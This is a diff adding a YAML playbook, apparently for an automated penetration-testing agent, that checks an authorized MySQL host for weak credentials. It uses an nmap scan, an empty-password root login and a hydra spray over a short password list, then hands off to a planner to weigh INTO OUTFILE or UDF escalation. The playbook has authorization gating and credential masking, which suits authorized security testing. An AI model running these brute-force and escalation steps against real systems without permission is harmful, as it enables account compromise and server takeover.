@@ -1,0 +1,66 @@
+id: mysql-weak-creds
+match:
+  goal_type: [exploit, enum]
+  asset_type: [service, ip]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Bounded MySQL credential check on authorized {host}:3306. The guard step names every binary and each later step re-checks its own before use, so a missing client skips cleanly instead of failing; nmap reads the server banner and auth plugin, the mysql client tries one empty-password root login without a socket, and hydra runs a lockout-safe two-thread spray over a short built-in list, stopping at the first hit. The spray writes to a 0600 temp file, prints only a hit count, and removes the file, so a recovered secret never reaches stdout or the activity log. INTO OUTFILE and UDF writes change server state: they are handed to the planner and their inverse must be recorded before use."
+vars: [host]
+noise: 4
+entry: low-priv-creds
+produces: [creds]
+reversible: false
+preconditions: [target-authorization-confirmed]
+steps:
+  - tool: bash
+    params:
+      command: |
+        missing=""
+        for t in nmap mysql hydra; do
+          command -v "$t" >/dev/null 2>&1 || missing="$missing $t"
+        done
+        if [ -n "$missing" ]; then echo "skip=mysql-weak-creds missing=${missing# }"; exit 0; fi
+        echo "guard=mysql-weak-creds tools=nmap,mysql,hydra"
+    needs_llm: false
+    timeout_seconds: 10
+    continue_on_error: false
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v nmap >/dev/null 2>&1 || { echo "skip=mysql-weak-creds missing=nmap"; exit 0; }
+        timeout 120 nmap -Pn -p 3306 -sV --version-light --script mysql-info {host} 2>&1 | head -60
+    needs_llm: false
+    timeout_seconds: 150
+    continue_on_error: true
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v mysql >/dev/null 2>&1 || { echo "skip=mysql-weak-creds missing=mysql"; exit 0; }
+        timeout 30 mysql --protocol=TCP --connect-timeout=5 -h {host} -P 3306 -u root --password= -N -e 'SELECT VERSION();' 2>&1 | head -10
+    needs_llm: false
+    timeout_seconds: 45
+    continue_on_error: true
+  - tool: bash
+    transport: proxy
+    params:
+      command: |
+        command -v hydra >/dev/null 2>&1 || { echo "skip=mysql-weak-creds missing=hydra"; exit 0; }
+        umask 077
+        out="$(mktemp)"
+        list="$(mktemp)"
+        printf '%s\n' root toor mysql admin letmein > "$list"
+        timeout 180 hydra -l root -P "$list" -t 2 -W 3 -f -s 3306 {host} mysql >"$out" 2>&1
+        echo "mysql_cred_hits=$(grep -c 'host:' "$out" 2>/dev/null || true)"
+        rm -f "$out" "$list"
+    needs_llm: false
+    timeout_seconds: 210
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the masked MySQL credential result for {host} to decide whether an approved file-write or UDF path is warranted. INTO OUTFILE and UDF creation change server state and are not reversible: record the exact inverse (file path or object name) before any write, and keep raw credentials out of context.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
